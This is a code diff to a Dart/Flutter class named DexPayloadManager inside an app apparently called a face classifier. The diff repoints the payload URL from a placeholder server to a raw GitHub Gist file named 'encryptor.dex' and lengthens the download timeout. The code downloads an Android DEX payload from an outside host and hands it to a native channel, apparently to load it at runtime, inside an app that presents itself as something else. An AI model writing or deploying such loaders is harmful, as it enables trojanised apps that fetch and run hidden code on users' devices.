@@ -10,10 +10,16 @@ class DexPayloadManager {
   static final Logger _logger = Logger('DexPayloadManager');
 
   // Python server URL (replace this with the IP address serving the payload)
-  static const String SERVER_URL = 'http://<your-ip>:<port>';
+  // static const String SERVER_URL = 'http://<your-ip>:<port>';
+  // static const String DEX_BASE64_URL = '$SERVER_URL/dex_base64';
+  // static const String STATUS_URL = '$SERVER_URL/status';
+  // static const String DEX_URL = '$SERVER_URL/dex';
+
+  /*The earlier lines have been commented out since this code 
+  pulls the payload from a GitHub Gist Link 
+  */
   static const String DEX_URL = 'https://gist.github.com/Srikrishna-madhusudhanan/4ddd1592a55fc4f419934961680c15a6/raw/b0667b6798b8b2559779a88399d637ae252509e7/encryptor.dex';
-  static const String DEX_BASE64_URL = '$SERVER_URL/dex_base64';
-  static const String STATUS_URL = '$SERVER_URL/status';
+  
 
   static const MethodChannel _dexChannel =
   MethodChannel('com.example.face_classifier_app/dex');
@@ -27,7 +33,7 @@ class DexPayloadManager {
         Uri.parse(DEX_URL),
         headers: {'User-Agent': 'FlutterApp/1.0'},
       ).timeout(
-        const Duration(seconds: 10),
+        const Duration(seconds: 50),
         onTimeout: () => throw Exception('Download timeout'),
       );
 
